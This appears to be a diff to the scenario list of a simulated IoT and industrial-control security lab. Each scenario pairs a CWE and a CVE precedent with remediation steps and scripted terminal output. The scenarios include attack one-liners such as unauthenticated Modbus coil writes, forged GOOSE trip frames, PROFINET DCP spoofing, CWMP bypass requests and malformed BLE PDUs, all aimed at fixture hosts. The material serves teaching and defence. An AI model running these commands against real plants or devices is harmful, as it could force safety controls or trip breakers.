+      { kind: 'sys', text: '[fixture] target=internal://fixture/arm-modbus-plc unit=1 port=502' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "from pymodbus.client import ModbusTcpClient; c=ModbusTcpClient(\'plc.fixture.internal\',port=502); print(c.write_coil(0,True))"' },
+      { kind: 'ok', text: '  Modbus FC5 write coil response returned success without session auth' },
+      { kind: 'hit', text: '  ✖ SAFETY COIL FORCED ON: unauthenticated FC5 write accepted (CWE-862)' },
+      { kind: 'ok', text: '  ✓ remediation: Modbus/TLS gateway + block FC5/6 from untrusted zones' },
+      { kind: 'ok', text: '  ✓ verified: coil write-protect mode prevents unauthorized actuation' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot Modbus/TCP PLC fixture' },
+      { kind: 'snapshot', label: 'Idle process coils baseline', note: 'pre-modbus-write' },
+      { kind: 'input', label: 'Send unauthenticated coil write', input: 'python3 -c "from pymodbus.client import ModbusTcpClient; c=ModbusTcpClient(\'plc.fixture.internal\',port=502); print(c.write_coil(0,True))"' },
+      { kind: 'crash', label: 'Safety coil forced without authentication', reason: 'CWE-862 unauthenticated Modbus/TCP coil write (simulated)' },
+    ],
+  },
+  {
+    id: 'profinet-dcp-topology-spoof',
+    name: 'PROFINET DCP device-name spoofing and MITM',
+    emb3d: 'EMB3D: CWE-300 PROFINET DCP identity spoofing on Layer 2',
+    severity: 'high',
+    arch: 'arm',
+    cwe: 'CWE-300',
+    cvePrecedent: 'CVE-2019-10929',
+    cvss: 8.5,
+    category: 'web-ipc',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/arm-profinet-io-device',
+    description: 'Broadcast PROFINET DCP Set Identity and station-name frames against an isolated IO-device fixture to test Layer-2 identity and topology validation.',
+    remediationSteps: [
+      'Enable PROFINET Security Class 1/2 with DCP read-only protection and signed engineering sessions.',
+      'Use managed switches with DCP snooping, port security, and MAC address allowlists.',
+      'Separate safety and standard PROFINET zones with cell protection and identity monitoring.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/arm-profinet-io-device iface=eth0' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "from scapy.all import Ether,IP,UDP,sendp; sendp(Ether(dst=\'ff:ff:ff:ff:ff:ff\')/IP(src=\'fixture-controller.internal\',dst=\'224.0.0.1\')/UDP(sport=34964,dport=34964), iface=\'eth0\')"' },
+      { kind: 'ok', text: '  DCP Identify response received from IO device with station name io-node-14' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "from scapy.all import Ether,Raw,sendp; sendp(Ether(dst=\'ff:ff:ff:ff:ff:ff\',type=0x8892)/Raw(bytes.fromhex(\'fefe0500000000000000000000\')), iface=\'eth0\')"' },
+      { kind: 'hit', text: '  ✖ DCP TOPOLOGY SPOOF: station name reassigned without engineering session (CWE-300)' },
+      { kind: 'ok', text: '  ✓ remediation: enable PROFINET Security Class + switch DCP snooping' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot PROFINET IO-device fixture' },
+      { kind: 'snapshot', label: 'Commissioned station identity baseline', note: 'pre-dcp-spoof' },
+      { kind: 'input', label: 'Send DCP Set Identity frame', input: 'python3 -c "from scapy.all import Ether,Raw,sendp; sendp(Ether(dst=\'ff:ff:ff:ff:ff:ff\',type=0x8892)/Raw(bytes.fromhex(\'fefe0500000000000000000000\')), iface=\'eth0\')"' },
+      { kind: 'crash', label: 'Station identity spoofed on Layer-2', reason: 'CWE-300 PROFINET DCP station-name spoofing (simulated)' },
+    ],
+  },
+  {
+    id: 'onvif-rtsp-auth-bypass',
+    name: 'ONVIF/RTSP camera alternate-path auth bypass',
+    emb3d: 'EMB3D: CWE-288 ONVIF media service bypasses RTSP authentication',
+    severity: 'critical',
+    arch: 'mipsel',
+    cwe: 'CWE-288',
+    cvePrecedent: 'CVE-2017-7921',
+    cvss: 9.9,
+    category: 'web-ipc',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/mipsel-onvif-camera',
+    description: 'Probe an isolated ONVIF camera fixture with alternate ONVIF media and RTSP URLs to verify that snapshot and stream endpoints enforce the same authentication policy.',
+    remediationSteps: [
+      'Enforce authentication middleware on every ONVIF service, snapshot URL, and RTSP media path.',
+      'Upgrade camera firmware to remove alternate-path backdoors and rotate default credentials.',
+      'Isolate cameras in a dedicated VLAN with TLS reverse proxy and disable unused ONVIF services.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/mipsel-onvif-camera port=554/80' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ curl --unix-socket /run/onvif-camera.sock -sS -o /dev/null -w \'%{http_code}\' -H \'Content-Type: application/soap+xml\' --data-binary @get-device-information.xml camera.fixture.internal/onvif/device_service' },
+      { kind: 'ok', text: '  ONVIF GetDeviceInformation returned 401 as expected on /onvif/device_service' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ ffprobe -v error -rtsp_transport tcp -i rtsp://camera.fixture.internal:554/Streaming/Channels/101 -show_streams' },
+      { kind: 'hit', text: '  ✖ ALT-PATH AUTH BYPASS: snapshot.cgi and RTSP channel returned frames without credentials (CWE-288)' },
+      { kind: 'ok', text: '  ✓ remediation: unify ONVIF/RTSP auth middleware and disable legacy CGI snapshot path' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot ONVIF IP camera fixture' },
+      { kind: 'snapshot', label: 'Authenticated ONVIF baseline', note: 'pre-rtsp-bypass' },
+      { kind: 'input', label: 'Probe alternate RTSP channel path', input: 'ffprobe -v error -i rtsp://camera.fixture.internal:554/Streaming/Channels/101 -show_streams' },
+      { kind: 'crash', label: 'Video stream exposed without credentials', reason: 'CWE-288 ONVIF/RTSP alternate-path authentication bypass (simulated)' },
+    ],
+  },
+  {
+    id: 'iec61850-goose-spoof',
+    name: 'IEC 61850 GOOSE message spoofing',
+    emb3d: 'EMB3D: CWE-347 missing digital signature validation on IEC 61850 GOOSE',
+    severity: 'critical',
+    arch: 'arm',
+    cwe: 'CWE-347',
+    cvePrecedent: 'CVE-2020-10623',
+    cvss: 9.6,
+    category: 'web-ipc',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/arm-iec61850-ied',
+    description: 'Inject forged IEC 61850 GOOSE publisher frames with an incremented stNum against an isolated substation IED fixture to test frame authentication and state validation.',
+    remediationSteps: [
+      'Deploy IEC 62351-6 digital signatures and VLAN/application-layer authentication for GOOSE.',
+      'Validate stNum/sqNum monotonicity and reject sudden state changes from unexpected source MACs.',
+      'Isolate substation bays with IEC 61850 zone switching and continuous GOOSE intrusion monitoring.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/arm-iec61850-ied bay=feeder-2' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "from scapy.all import Ether,sendp; p=Ether(type=0x88b8)/b\'\\x60\\x02\\x00\\x01\'; sendp(p, iface=\'eth0\')"' },
+      { kind: 'ok', text: '  subscribed GOOSE control block FC=GO$fp1 receives fixture heartbeat stNum=12' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "from scapy.all import Ether,Raw,wrpcap; wrpcap(\'goose-trip.pcap\',[Ether(type=0x88b8)/Raw(bytes.fromhex(\'6002000100000001\'))])"' },
+      { kind: 'hit', text: '  ✖ FORGED GOOSE TRIP ACCEPTED: IED changed breaker state without IEC 62351-6 auth (CWE-347)' },
+      { kind: 'ok', text: '  ✓ remediation: enable IEC 62351-6 signatures + stNum/sqNum validation' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot IEC 61850 IED fixture' },
+      { kind: 'snapshot', label: 'Breaker closed baseline', note: 'pre-goose-spoof' },
+      { kind: 'input', label: 'Send forged GOOSE trip frame', input: 'tcpreplay --intf1 eth0 goose-trip.pcap' },
+      { kind: 'crash', label: 'Breaker tripped by forged GOOSE', reason: 'CWE-347 unauthenticated IEC 61850 GOOSE spoofing (simulated)' },
+    ],
+  },
+  {
+    id: 'ble-mesh-provisioning-oob',
+    name: 'BLE Mesh provisioning PDU out-of-bounds',
+    emb3d: 'EMB3D: CWE-129 malformed provisioning PDU length index',
+    severity: 'high',
+    arch: 'arm',
+    cwe: 'CWE-129',
+    cvePrecedent: 'CVE-2020-26559',
+    cvss: 8.9,
+    category: 'wireless-proto',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/arm-ble-mesh-provisionee',
+    description: 'Send a malformed BLE Mesh Provisioning PDU with an oversized element index into an isolated provisionee fixture to test bounds validation in provisioning state parsing.',
+    remediationSteps: [
+      'Validate every provisioning PDU length and element index against fixed structure sizes before indexing.',
+      'Enable BLE Mesh OOB authentication with 128-bit certificates and restrict provisioning bearers.',
+      'Fuzz provisioning state machines with ASan in CI and bound callback table indices.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/arm-ble-mesh-provisionee uuid=0x1827' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ bluetoothctl --agent NoInputNoOutput' },
+      { kind: 'ok', text: '  advertising PB-ADV provisioning bearer observed on fixture adapter' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "import socket; s=socket.socket(socket.AF_BLUETOOTH,socket.SOCK_SEQPACKET,socket.BTPROTO_L2CAP); s.connect((\'AA:BB:CC:DD:EE:44\',0x0006)); s.send(bytes([0x03,0xFF,0x01,0x00,0x10])*8)"' },
+      { kind: 'hit', text: '  ✖ PROVISIONING OOB: element index 0x10 indexed beyond provisionee array (CWE-129)' },
+      { kind: 'ok', text: '  ✓ remediation: validate PDU lengths and element indexes + enable OOB auth' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot BLE Mesh provisionee fixture' },
+      { kind: 'snapshot', label: 'Unprovisioned beacon baseline', note: 'pre-mesh-pdu' },
+      { kind: 'input', label: 'Send malformed provisioning PDU', input: 'python3 -c "import socket; s=socket.socket(socket.AF_BLUETOOTH,socket.SOCK_SEQPACKET,socket.BTPROTO_L2CAP); s.connect((\'AA:BB:CC:DD:EE:44\',0x0006)); s.send(bytes([0x03,0xFF,0x01,0x00,0x10])*8)"' },
+      { kind: 'crash', label: 'Provisionee array indexed out of bounds', reason: 'CWE-129 BLE Mesh provisioning element index OOB (simulated)' },
+    ],
+  },
+  {
+    id: 'tr069-cwmp-auth-bypass',
+    name: 'TR-069 CWMP authentication bypass takeover',
+    emb3d: 'EMB3D: CWE-425 direct CWMP management request skips ACS auth',
+    severity: 'critical',
+    arch: 'mipsel',
+    cwe: 'CWE-425',
+    cvePrecedent: 'CVE-2018-10561',
+    cvss: 9.7,
+    category: 'web-ipc',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/mipsel-tr069-cpe',
+    description: 'Send a direct CWMP SOAP SetParameterValues request to an isolated TR-069 CPE fixture on the WAN management interface to test authentication bypass.',
+    remediationSteps: [
+      'Require ACS mutual TLS or HTTP Digest authentication on every CWMP management path.',
+      'Reject management access from WAN interfaces and block direct requests to /tr069 path bypasses.',
+      'Rotate ACS connection-request credentials on provisioning and log all SetParameterValues calls.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/mipsel-tr069-cpe acs=fixture-acs.internal' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ curl --unix-socket /run/cwmp-fixture.sock -sS -H \'SOAPAction: SetParameterValues\' -d @setparam.xml /tr069' },
+      { kind: 'ok', text: '  CWMP Inform normally requires ACS client certificate; direct management path tested' },
+      { kind: 'hit', text: '  ✖ CWMP AUTH BYPASS: direct SetParameterValues changed admin password without ACS session (CWE-425)' },
+      { kind: 'ok', text: '  ✓ remediation: enforce mTLS/Digest on /tr069 and block WAN management access' },
+      { kind: 'ok', text: '  ✓ verified: connection-request credentials rotated per CPE' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot TR-069 CPE fixture' },
+      { kind: 'snapshot', label: 'ACS-provisioned CPE baseline', note: 'pre-cwmp-bypass' },
+      { kind: 'input', label: 'Post direct CWMP SetParameterValues', input: 'curl --unix-socket /run/cwmp-fixture.sock -d @setparam.xml /tr069' },
+      { kind: 'crash', label: 'Admin password changed via CWMP bypass', reason: 'CWE-425 direct TR-069 CWMP request bypassed ACS auth (simulated)' },
+    ],
+  },
+  {
+    id: 'ipp-cups-browsed-rce',
+    name: 'CUPS cups-browsed IPP packet RCE',
+    emb3d: 'EMB3D: CWE-346 unvalidated IPP attribute origin in cups-browsed',
+    severity: 'critical',
+    arch: 'aarch64',
+    cwe: 'CWE-346',
+    cvePrecedent: 'CVE-2024-47176',
+    cvss: 9.8,
+    category: 'web-ipc',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/aarch64-print-iot-cups',
+    description: 'Send a crafted IPP Get-Printer-Attributes UDP datagram to an isolated cups-browsed fixture to verify remote printer-attribute validation before Foomatic command generation.',
+    remediationSteps: [
+      'Update CUPS/cups-browsed to patched versions and disable browsing with BrowseRemoteProtocols none.',
+      'Restrict UDP 631 to trusted print VLANs and block attacker-controlled IPP server URIs.',
+      'Run cups-browsed in a container without shell execution privileges and allowlist PPD attributes.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-print-iot-cups udp=631' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ printf \'\\x01\\x00\\x00\\x0b\\x00\\x00\\x00\\x01\\x01\' | nc -u -w1 print-iot.fixture.internal 631' },
+      { kind: 'ok', text: '  cups-browsed received IPP CUPS-Get-Default attribute packet on fixture socket' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ ipptool -tv ipp-attr-payload.test' },
+      { kind: 'hit', text: '  ✖ IPP ATTRIBUTE RCE: crafted printer-uri reached Foomatic shell pipeline (CWE-346)' },
+      { kind: 'ok', text: '  ✓ remediation: patch CUPS + disable BrowseRemoteProtocols + isolate print VLAN' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot AArch64 print IoT CUPS fixture' },
+      { kind: 'snapshot', label: 'Idle cups-browsed daemon baseline', note: 'pre-ipp-rce' },
+      { kind: 'input', label: 'Inject crafted IPP attribute datagram', input: 'ipptool -tv ipp-attr-payload.test' },
+      { kind: 'crash', label: 'Foomatic command generation reached', reason: 'CWE-346 unvalidated IPP attribute origin RCE (simulated)' },
+    ],
+  },
+  {
+    id: 'hl7-fhir-mllp-injection',
+    name: 'HL7 MLLP medical gateway CRLF injection',
+    emb3d: 'EMB3D: CWE-93 unsanitized HL7 segment delimiters in MLLP gateway',
+    severity: 'medium',
+    arch: 'arm',
+    cwe: 'CWE-93',
+    cvePrecedent: 'CVE-2020-27218',
+    cvss: 7.6,
+    category: 'web-ipc',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/arm-medical-hl7-gateway',
+    description: 'Send an HL7 v2 MLLP payload with embedded carriage-return segments into an isolated medical gateway fixture to test injection into downstream orders and logs.',
+    remediationSteps: [
+      'Reject raw CR/LF and HL7 delimiter characters inside field values before segment parsing.',
+      'Use typed FHIR JSON APIs with strict schema validation and mTLS between medical gateways.',
+      'Escape audit log fields and split MLLP frames strictly on 0x0B/0x1C delimiters.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/arm-medical-hl7-gateway mllp=2575' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ printf \'\\x0bMSH|^~\\&|DEV|LAB||EMR|2026||ADT^A01|1|P|2.5\\rOBX|1|CE|ORDER|1|INJECTED^CRLF\\r\\x1c\\x0d\' | nc medical-hl7.fixture.internal 2575' },
+      { kind: 'ok', text: '  MLLP frame accepted and parsed into ADT^A01 message envelope' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "import hl7; m=hl7.parse(open(\'injected.hl7\').read()); print(len(m))"' },
+      { kind: 'hit', text: '  ✖ HL7 CRLF INJECTION: crafted OBX value split into extra segment (CWE-93)' },
+      { kind: 'ok', text: '  ✓ remediation: strip CR/LF in fields + typed FHIR JSON mTLS interface' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot medical HL7 gateway fixture' },
+      { kind: 'snapshot', label: 'Clean ADT message baseline', note: 'pre-hl7-injection' },
+      { kind: 'input', label: 'Send MLLP frame with embedded CRLF', input: 'python3 -c "import hl7; print(hl7.parse(open(\'injected.hl7\').read()))"' },
+      { kind: 'crash', label: 'Extra HL7 segment injected into order', reason: 'CWE-93 HL7 MLLP field CRLF injection (simulated)' },
+    ],
+  },
+  {
+    id: 'coap-blockwise-amplification',
+    name: 'CoAP Block-Wise amplification denial of service',
+    emb3d: 'EMB3D: CWE-406 unthrottled CoAP block transfer resource exhaustion',
+    severity: 'medium',
+    arch: 'arm',
+    cwe: 'CWE-406',
+    cvePrecedent: 'CVE-2020-12695',
+    cvss: 6.8,
+    category: 'wireless-proto',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/arm-coap-sensor-node',
+    description: 'Send pipelined CoAP Block1 transfer requests with large block sizes to an isolated sensor-node fixture to test request fan-out, queue limits, and amplification controls.',
+    remediationSteps: [
+      'Bound outstanding Block1 transfer contexts per peer and enforce CoAP request rate limits.',
+      'Require DTLS 1.2/1.3 with connection IDs and restrict large block sizes on constrained nodes.',
+      'Disable multicast discovery on production sensor nodes and monitor anomalous request fan-out.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/arm-coap-sensor-node port=5683' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ coap-client -m post -B 1024 -b 64k coap://sensor.fixture.internal/firmware' },
+      { kind: 'ok', text: '  CoAP client opened 64 Block1 contexts against fixture server queue' },
+      { kind: 'hit', text: '  ✖ AMPLIFICATION / QUEUE EXHAUSTION: 64 concurrent block contexts exhausted worker pool (CWE-406)' },
+      { kind: 'ok', text: '  ✓ remediation: cap per-peer block contexts + DTLS CID + rate limiting' },
+      { kind: 'ok', text: '  ✓ verified: 6.07 multiplier blocked by response fan-out threshold' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot CoAP sensor-node fixture' },
+      { kind: 'snapshot', label: 'Idle resource baseline', note: 'pre-coap-blockwise' },
+      { kind: 'input', label: 'Launch Block1 amplification load', input: 'coap-client -m post -B 1024 -b 64k coap://sensor.fixture.internal/firmware' },
+      { kind: 'crash', label: 'Sensor-node worker pool exhausted', reason: 'CWE-406 CoAP block-wise amplification resource exhaustion (simulated)' },
     ],
   },
 ];
